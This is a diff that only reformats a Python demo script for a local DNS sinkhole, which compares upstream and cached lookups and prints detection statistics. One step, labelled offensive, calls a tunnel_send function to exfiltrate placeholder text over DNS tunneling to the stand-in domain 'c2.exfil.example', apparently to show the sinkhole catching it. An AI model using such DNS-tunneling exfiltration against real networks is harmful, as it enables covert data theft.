@@ -42,7 +42,7 @@ def _query(name: str, qtype: str = "A", timeout: float = 3.0):
 
 
 def _first_a(record) -> str:
-    for rr in (record.rr if record else []):
+    for rr in record.rr if record else []:
         if rr.rtype == QTYPE.A:
             return str(rr.rdata)
     return "-"
@@ -57,9 +57,12 @@ def main() -> int:
 
     loop = asyncio.new_event_loop()
     thread = threading.Thread(
-        target=lambda: (asyncio.set_event_loop(loop),
-                        loop.run_until_complete(sinkhole.serve_forever())),
-        daemon=True)
+        target=lambda: (
+            asyncio.set_event_loop(loop),
+            loop.run_until_complete(sinkhole.serve_forever()),
+        ),
+        daemon=True,
+    )
     thread.start()
     time.sleep(0.5)  # let the listener bind
 
@@ -74,20 +77,28 @@ def main() -> int:
     t1 = time.perf_counter()
     _query("example.com")
     t2 = time.perf_counter()
-    print(f"   -> first {1000*(t1-t0):.1f} ms (upstream), "
-          f"repeat {1000*(t2-t1):.1f} ms (cache)\n")
+    print(
+        f"   -> first {1000 * (t1 - t0):.1f} ms (upstream), "
+        f"repeat {1000 * (t2 - t1):.1f} ms (cache)\n"
+    )
 
     print("3) Offensive: exfiltrate a secret over DNS tunneling:")
-    result = tunnel_send(b"the quick brown fox jumps over the lazy dog " * 3,
-                         "c2.exfil.example", host=HOST, port=PORT)
+    result = tunnel_send(
+        b"the quick brown fox jumps over the lazy dog " * 3,
+        "c2.exfil.example",
+        host=HOST,
+        port=PORT,
+    )
     print(f"   -> sent {result.sent} tunneling queries under {result.domain}\n")
 
     time.sleep(0.3)
     s = sinkhole.store.stats()
     print("Stats:")
-    print(f"   total={s['total']} blocked={s['blocked']} "
-          f"({s['block_rate']*100:.0f}%) cached={s['cached']} "
-          f"allowed={s['allowed']} alerts={s['alert_count']}")
+    print(
+        f"   total={s['total']} blocked={s['blocked']} "
+        f"({s['block_rate'] * 100:.0f}%) cached={s['cached']} "
+        f"allowed={s['allowed']} alerts={s['alert_count']}"
+    )
     print(f"   cache hit ratio (resolver): {sinkhole.resolver.cache.stats()['hit_ratio']}")
     if s["recent_alerts"]:
         a = s["recent_alerts"][0]
